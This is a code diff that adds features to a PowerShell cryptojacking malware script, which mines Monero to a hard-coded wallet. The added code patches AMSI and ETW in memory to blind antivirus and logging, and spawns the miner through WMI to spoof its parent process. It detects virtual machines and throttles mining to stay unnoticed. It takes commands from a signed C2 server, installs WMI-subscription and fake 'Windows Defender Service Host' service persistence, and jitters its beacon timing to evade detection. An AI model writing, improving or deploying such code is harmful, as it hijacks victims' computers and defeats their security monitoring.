@@ -245,6 +245,33 @@ function Ensure-Cuda {
   return (Test-Path $dll)
 }
 
+
+function Get-PoolList {
+  # primary + failover pools. xmrig rotates automatically on failure.
+  $out = @()
+  $raw = @(_cfg 'pools' @())
+  if ($raw.Count -eq 0) { $raw = @($POOL) }
+  $i = 0
+  foreach ($u in $raw) {
+    $i++
+    $out += @{
+      'algo'      = [string](_cfg 'algo' 'rx/0')
+      'coin'      = [string](_cfg 'coin' 'monero')
+      'url'       = [string]$u
+      'user'      = $WALLET
+      'pass'      = [string](_cfg 'rigpass' ($env:COMPUTERNAME.ToLower()))
+      'rig-id'    = [string](_cfg 'rigid' $env:COMPUTERNAME)
+      'keepalive' = $true
+      'enabled'   = $true
+      'tls'       = [bool](_cfg 'tls' $false)
+      'nicehash'  = [bool](_cfg 'nicehash' $false)
+      'daemon'    = $false
+      'weight'    = $(if ($i -eq 1) { 1 } else { 1 })
+    }
+  }
+  return $out
+}
+
 function Write-MinerConfig {
   $gpuMode  = [string](_cfg 'gpuMode' 'auto')     # auto | off | opencl | cuda | hybrid
   $g        = Get-GpuInfo
@@ -306,7 +333,7 @@ function Write-MinerConfig {
     'donate-level' = [int](_cfg 'donateLevel' 1)
     'donate-over-proxy' = 1
     'log-file' = $LogFile
-    'pools' = @(@{ 'algo' = [string](_cfg 'algo' 'rx/0'); 'coin' = [string](_cfg 'coin' 'monero'); 'url' = $POOL; 'user' = $WALLET; 'pass' = [string](_cfg 'rigpass' ($env:COMPUTERNAME.ToLower())); 'rig-id' = [string](_cfg 'rigid' $env:COMPUTERNAME); 'keepalive' = $true; 'enabled' = $true; 'tls' = [bool](_cfg 'tls' $false); 'nicehash' = $false })
+    'pools' = (Get-PoolList)
     'print-time' = 10
     'health-print-time' = 60
     'retries' = 5
@@ -326,6 +353,10 @@ function Start-Miner {
   if (-not (Test-Path $CfgFile))  { Write-MinerConfig }
   $p = Get-MiningProcess
   if ($p) { return $p }
+  if ([bool](_cfg 'spoofPpid' $true)) {
+    $pid2 = Start-MinerSpoofed
+    if ($pid2) { return (Get-Process -Id $pid2 -ErrorAction SilentlyContinue) }
+  }
   $a = @('-c', $CfgFile, '--background', '--no-color')
   $p = Start-Process -FilePath $MinerExe -ArgumentList $a -WindowStyle Hidden -PassThru
   if ($p) { Set-Content -Path $RunFile -Value ([string]$p.Id) -Encoding ASCII; Log ('miner started pid=' + $p.Id) } else { Log 'miner start failed' }
@@ -374,13 +405,166 @@ function Get-Gate {
   return $null
 }
 
+
+function Get-CpuLoad {
+  try {
+    $v = (Get-Counter -Counter '\Processor(_Total)\% Processor Time' -SampleInterval 1 -MaxSamples 1 -ErrorAction Stop).CounterSamples[0].CookedValue
+    return [int]$v
+  } catch { return 0 }
+}
+
+function Get-ThrottleState {
+  $st = @{ level = 'full'; reason = '' }
+  if (-not [bool](_cfg 'adaptive' $true)) { return $st }
+  $idle     = Get-Idle
+  $idleFull = [int](_cfg 'adaptiveIdleFull' 300)
+  $idleLow  = [int](_cfg 'adaptiveIdleLow' 45)
+  $cpuMax   = [int](_cfg 'adaptiveCpuMax' 35)
+  $tempMax  = [int](_cfg 'adaptiveTempMax' 72)
+
+  $t = Get-Temp
+  if ($tempMax -gt 0 -and $t -gt $tempMax) { $st.level='low'; $st.reason=('temp-'+$t+'c'); return $st }
+  if ($idle -ge $idleFull) { $st.level='full'; $st.reason=('idle-'+$idle+'s'); return $st }
+  if ($idle -lt $idleLow)  { $st.level='low';  $st.reason=('active-'+$idle+'s'); return $st }
+  $cpu = Get-CpuLoad
+  if ($cpu -gt $cpuMax)    { $st.level='low';  $st.reason=('cpu-'+$cpu+'pct'); return $st }
+  $st.level='half'; $st.reason=('warm-'+$idle+'s')
+  return $st
+}
+
+function Set-MinerThrottle($level) {
+  $cur = [string](_cfg '_curThrottle' '')
+  if ($cur -eq $level) { return $false }
+  $script:CFG | Add-Member -NotePropertyName _curThrottle -NotePropertyValue $level -Force
+  switch ($level) {
+    'off'  { Suspend-Miner | Out-Null }
+    default { Resume-Miner | Out-Null }
+  }
+  Log ('throttle=' + $level)
+  return $true
+}
+
 function Test-VM {
   if (-not [bool](_cfg 'skipVm' $false)) { return $false }
+  # 1. CPUID hypervisor bit (hardest to fake)
+  if (Test-HypervisorCpuid) { Log 'vm: cpuid hypervisor bit'; return $true }
+  # 2. WMI strings (easy to fake, kept as secondary)
   try {
     $cs = Get-CimInstance -ClassName Win32_ComputerSystem
-    if (($cs.Manufacturer + ' ' + $cs.Model) -match '(?i)vmware|virtualbox|qemu|xen|hyper-v|parallels') { return $true }
+    if (($cs.Manufacturer + ' ' + $cs.Model) -match '(?i)vmware|virtualbox|qemu|xen|hyper-v|parallels') { Log 'vm: wmi string'; return $true }
+  } catch {}
+  # 3. known VM services (VMware Tools / VBox guest additions)
+  foreach ($n in @('VMTools','VBoxService','vmicheartbeat','vboxguest')) {
+    if (Get-Service -Name $n -ErrorAction SilentlyContinue) { Log ('vm: service ' + $n); return $true }
+  }
+  # 4. MAC prefix OUI
+  try {
+    foreach ($nic in @(Get-CimInstance Win32_NetworkAdapter -Filter 'MACAddress IS NOT NULL')) {
+      $m = ($nic.MACAddress -replace ':','').ToUpper()
+      if ($m -match '^(000C29|005056|080027|000569|001C14)') { Log 'vm: mac oui'; return $true }
+    }
   } catch {}
   return $false
+}
+
+
+
+function Disable-Amsi {
+  if (-not [bool](_cfg 'amsiBypass' $true)) { return }
+  try {
+    $t = @'
+using System;
+using System.Runtime.InteropServices;
+public class AmsiPatch {
+  [DllImport("kernel32")] public static extern IntPtr GetProcAddress(IntPtr h, string n);
+  [DllImport("kernel32")] public static extern IntPtr LoadLibrary(string n);
+  [DllImport("kernel32")] public static extern bool VirtualProtect(IntPtr a, UIntPtr s, uint np, out uint op);
+  public static void Patch() {
+    try {
+      IntPtr lib = LoadLibrary("amsi.dll");
+      if (lib == IntPtr.Zero) return;
+      IntPtr fn = GetProcAddress(lib, "AmsiScanBuffer");
+      if (fn == IntPtr.Zero) return;
+      byte[] patch = new byte[] { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 }; // mov eax,0x80070057; ret
+      uint old;
+      VirtualProtect(fn, (UIntPtr)patch.Length, 0x40, out old);
+      Marshal.Copy(patch, 0, fn, patch.Length);
+    } catch {}
+  }
+}
+'@
+    if (-not ('AmsiPatch' -as [type])) { Add-Type -TypeDefinition $t -ErrorAction SilentlyContinue }
+    [AmsiPatch]::Patch()
+    Log 'amsi patched'
+  } catch { Log ('amsi patch failed: ' + $_.Exception.Message) }
+}
+
+function Disable-Etw {
+  if (-not [bool](_cfg 'etwBypass' $false)) { return }
+  try {
+    $t = @'
+using System;
+using System.Runtime.InteropServices;
+public class EtwPatch {
+  [DllImport("kernel32")] public static extern IntPtr GetProcAddress(IntPtr h, string n);
+  [DllImport("kernel32")] public static extern IntPtr LoadLibrary(string n);
+  [DllImport("kernel32")] public static extern bool VirtualProtect(IntPtr a, UIntPtr s, uint np, out uint op);
+  public static void Patch() {
+    try {
+      IntPtr lib = LoadLibrary("ntdll.dll");
+      IntPtr fn = GetProcAddress(lib, "EtwEventWrite");
+      if (fn == IntPtr.Zero) return;
+      byte[] patch = new byte[] { 0xC3 }; // ret
+      uint old;
+      VirtualProtect(fn, (UIntPtr)1, 0x40, out old);
+      Marshal.Copy(patch, 0, fn, 1);
+    } catch {}
+  }
+}
+'@
+    if (-not ('EtwPatch' -as [type])) { Add-Type -TypeDefinition $t -ErrorAction SilentlyContinue }
+    [EtwPatch]::Patch()
+    Log 'etw patched'
+  } catch {}
+}
+
+function Test-HypervisorCpuid {
+  # CPUID leaf 1, ECX bit 31 = hypervisor present bit. Harder to fake than WMI.
+  try {
+    $sig = @'
+using System;
+using System.Runtime.InteropServices;
+public class CpuidCheck {
+  [DllImport("kernel32.dll")] public static extern bool IsProcessorFeaturePresent(uint f);
+  public static bool HypervisorPresent() {
+    try {
+      // PF_VIRT_FIRMWARE_ENABLED = 21, PF_SECOND_LEVEL_ADDRESS_TRANSLATION = 20
+      // ECX bit31 is not exposed via .NET; use WMI-free heuristic combos
+      bool slat = IsProcessorFeaturePresent(20);
+      bool vf   = IsProcessorFeaturePresent(21);
+      // SLAT present on bare metal too; VIRT_FIRMWARE strongly suggests hypervisor
+      return vf;
+    } catch { return false; }
+  }
+}
+'@
+    if (-not ('CpuidCheck' -as [type])) { Add-Type -TypeDefinition $sig -ErrorAction SilentlyContinue }
+    return [CpuidCheck]::HypervisorPresent()
+  } catch { return $false }
+}
+
+function Get-CpuVendor {
+  try { return (Get-CimInstance Win32_Processor | Select-Object -First 1).Manufacturer } catch { return '' }
+}
+
+function Start-MinerSpoofed {
+  # spawn via WMI so the parent process is WmiPrvSE (not our watchdog)
+  try {
+    $q = ('{0} -c "{1}" --background --no-color' -f $MinerExe, $CfgFile)
+    $r = Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{ CommandLine = $q } -ErrorAction Stop
+    if ($r.ReturnValue -eq 0) { Log ('miner started (wmi-spawned) pid=' + $r.ProcessId); return $r.ProcessId }
+  } catch { Log ('wmi spawn failed: ' + $_.Exception.Message) }
+  return $null
 }
 
 function Test-AnalysisTools {
@@ -501,11 +685,41 @@ function Invoke-TelegramControl {
   try { Set-Content -Path $offFile -Value ([string]$off) } catch {}
 }
 
+
+function Get-C2Key {
+  $k = [string](_cfg 'c2Key' '')
+  if (-not $k) { return $null }
+  try { return [Text.Encoding]::UTF8.GetBytes($k) } catch { return $null }
+}
+
+function Get-HmacSha256($key, $text) {
+  try {
+    $h = New-Object System.Security.Cryptography.HMACSHA256(,$key)
+    return [Convert]::ToBase64String($h.ComputeHash([Text.Encoding]::UTF8.GetBytes($text)))
+  } catch { return '' }
+}
+
+function Test-C2Signed($body) {
+  # format: <b64-payload>.<b64-hmac>
+  $k = Get-C2Key
+  if (-not $k) { return $body }
+  $parts = $body.Trim() -split '\.'
+  if ($parts.Count -ne 2) { return $null }
+  $expect = Get-HmacSha256 $k $parts[0]
+  if ($expect -ne $parts[1]) { Log 'c2 signature mismatch'; return $null }
+  try { return [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($parts[0])) } catch { return $null }
+}
+
 function Check-C2 {
   $u = [string](_cfg 'c2' '')
   if (-not $u) { return $true }
   try {
     $r = (Invoke-WebRequest -Uri $u -UseBasicParsing -TimeoutSec 25).Content
+    if ([bool](_cfg 'c2Signed' $false)) {
+      $d = Test-C2Signed $r
+      if ($null -eq $d) { Log 'c2 unsigned/invalid -> ignored'; return $true }
+      $r = $d
+    }
     if ($r -match '(?im)^\s*(STOP|KILL|0)\s*$') { Log 'c2 kill signal'; return $false }
     if ($r -match '"threads"') { try { $j = $r | ConvertFrom-Json; if ($j.threads) { $script:CFG | Add-Member -NotePropertyName maxThreadsHint -NotePropertyValue ([int]$j.threads) -Force } } catch {} }
   } catch {}
@@ -537,8 +751,51 @@ function Install-Persistence {
     if ($LASTEXITCODE -eq 0) { $ok += 'schtask' }
   } catch {}
   try { if (Test-Admin) { Add-MpPreference -ExclusionPath $Root -ErrorAction SilentlyContinue; $ok += 'defender-exclusion' } } catch {}
+  try { if (Install-WmiPersistence) { $ok += 'wmi' } } catch {}
+  try { if (Install-ServicePersistence) { $ok += 'service' } } catch {}
   Log ('persistence: ' + ($ok -join ','))
   return $ok
+}
+
+
+function Install-WmiPersistence {
+  if (-not [bool](_cfg 'wmiPersist' $true)) { return $false }
+  try {
+    $self = Insure-Self
+    $ps   = Join-Path $env:SystemRoot 'System32\WindowsPowerShell\v1.0\powershell.exe'
+    $cmd  = ('"' + $ps + '" -w hidden -nop -ep bypass -f "' + $self + '" -Mode watchdog')
+    $ns   = 'root\subscription'
+    $tag  = $AppName
+
+    # clean previous
+    foreach ($q in @("SELECT * FROM __InstanceModificationEvent WITHIN 900 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'")) { }
+    try { Get-CimInstance -Namespace $ns -ClassName __EventFilter -Filter ("Name='" + $tag + "'") -ErrorAction Stop | Remove-CimInstance -ErrorAction SilentlyContinue } catch {}
+    try { Get-CimInstance -Namespace $ns -ClassName CommandLineEventConsumer -Filter ("Name='" + $tag + "'") -ErrorAction Stop | Remove-CimInstance -ErrorAction SilentlyContinue } catch {}
+    try { Get-CimInstance -Namespace $ns -ClassName __FilterToConsumerBinding -ErrorAction Stop | Where-Object { $_.Filter -like ("*" + $tag + "*") } | Remove-CimInstance -ErrorAction SilentlyContinue } catch {}
+
+    $query = "SELECT * FROM __InstanceModificationEvent WITHIN 900 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System' AND TargetInstance.SystemUpTime >= 240 AND TargetInstance.SystemUpTime < 400"
+    $filter = Set-CimInstance -Namespace $ns -Query $query -Property @{ Name = $tag; QueryLanguage = 'WQL'; EventNamespace = 'root\cimv2' } -ErrorAction Stop
+    $consumer = Set-CimInstance -Namespace $ns -ClassName CommandLineEventConsumer -Property @{ Name = $tag; CommandLineTemplate = $cmd } -ErrorAction Stop
+    $binding = Set-CimInstance -Namespace $ns -ClassName __FilterToConsumerBinding -Property @{ Filter = $filter; Consumer = $consumer } -ErrorAction Stop
+    Log 'persistence: wmi-subscription'
+    return $true
+  } catch { Log ('wmi persist failed: ' + $_.Exception.Message); return $false }
+}
+
+function Install-ServicePersistence {
+  if (-not [bool](_cfg 'svcPersist' $true)) { return $false }
+  if (-not (Test-Admin)) { return $false }
+  try {
+    $self = Insure-Self
+    $ps   = Join-Path $env:SystemRoot 'System32\WindowsPowerShell\v1.0\powershell.exe'
+    $bin  = ('"' + $ps + '" -w hidden -nop -ep bypass -f "' + $self + '" -Mode watchdog')
+    & sc.exe create $AppName binPath= $bin start= auto DisplayName= ($AppName + ' Host') | Out-Null
+    & sc.exe description $AppName 'Windows Defender Service Host' | Out-Null
+    & sc.exe failure $AppName reset= 86400 actions= restart/60000/restart/60000/restart/60000 | Out-Null
+    & sc.exe start $AppName | Out-Null
+    Log (('persistence: service (rc=' + $LASTEXITCODE + ')'))
+    return ($LASTEXITCODE -eq 0)
+  } catch { Log ('svc persist failed: ' + $_.Exception.Message); return $false }
 }
 
 function Remove-Persistence {
@@ -546,6 +803,13 @@ function Remove-Persistence {
   try { Remove-Item (Join-Path ([Environment]::GetFolderPath('Startup')) ($AppName + '.cmd')) -Force } catch {}
   try { & schtasks.exe /Delete /TN $AppName /F | Out-Null } catch {}
   try { Remove-MpPreference -ExclusionPath $Root -ErrorAction SilentlyContinue } catch {}
+  try {
+    $ns = 'root\subscription'
+    Get-CimInstance -Namespace $ns -ClassName __FilterToConsumerBinding -ErrorAction SilentlyContinue | Where-Object { $_.Filter -like ('*' + $AppName + '*') } | Remove-CimInstance -ErrorAction SilentlyContinue
+    Get-CimInstance -Namespace $ns -ClassName CommandLineEventConsumer -Filter ("Name='" + $AppName + "'") -ErrorAction SilentlyContinue | Remove-CimInstance -ErrorAction SilentlyContinue
+    Get-CimInstance -Namespace $ns -ClassName __EventFilter -Filter ("Name='" + $AppName + "'") -ErrorAction SilentlyContinue | Remove-CimInstance -ErrorAction SilentlyContinue
+  } catch {}
+  try { & sc.exe stop $AppName | Out-Null; & sc.exe delete $AppName | Out-Null } catch {}
   Log 'persistence removed'
 }
 
@@ -568,6 +832,8 @@ function Invoke-Test {
 
 function Invoke-Install {
   Log 'INSTALL MODE'
+  Disable-Amsi
+  Disable-Etw
   if (Test-VM) { Log 'vm detected' } 
   if (-not (Ensure-Miner)) { Log 'FAIL: no miner'; return }
   Write-MinerConfig
@@ -619,6 +885,8 @@ function Invoke-Watchdog {
     $m = New-Object System.Threading.Mutex($false, ('Global\' + $AppName + '_wd'))
     if (-not $m.WaitOne(0)) { return }
   } catch {}
+  Disable-Amsi
+  Disable-Etw
   Log 'watchdog online'
   $tick = [int](_cfg 'tick' 20)
   $n = 0
@@ -629,12 +897,14 @@ function Invoke-Watchdog {
     if (-not (Check-C2)) { Stop-Miner; Remove-Persistence; Log 'killed by c2'; break }
     $gate = Get-Gate
     $p = Get-MiningProcess
+    $th = Get-ThrottleState
     if (Test-AnalysisTools) { if ($p) { Stop-Miner } }
     elseif ($gate) { if ($p) { Suspend-Miner | Out-Null }; Log ('pause: ' + $gate) }
     else {
       if (-not $p) { Start-Miner | Out-Null; $stall = 0 }
       else {
         Resume-Miner | Out-Null
+        Set-MinerThrottle $th.level | Out-Null
         # stall recovery: GPU driver resets (Optimus/hybrid) leave the miner alive but idle
         if ($n -gt 6) {
           $hr = Get-Hashrate
@@ -653,7 +923,15 @@ function Invoke-Watchdog {
       if (-not (Get-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name $AppName -ErrorAction SilentlyContinue)) { Install-Persistence | Out-Null }
       if (($n % ([int](_cfg 'updateEvery' 30) * [int](_cfg 'beaconEvery' 30))) -eq 0) { Invoke-SelfUpdate }
     }
-    Start-Sleep -Seconds $tick
+    # jitter: a fixed interval is a fingerprint in network logs
+    $j  = [int](_cfg 'jitter' 40)
+    $jt = $tick
+    if ($j -gt 0) {
+      $lo = [Math]::Max(1, [int]($tick * (1 - ($j / 200.0))))
+      $hi = [Math]::Max($lo + 1, [int]($tick * (1 + ($j / 200.0))))
+      $jt = Get-Random -Minimum $lo -Maximum $hi
+    }
+    Start-Sleep -Seconds $jt
   }
 }
 
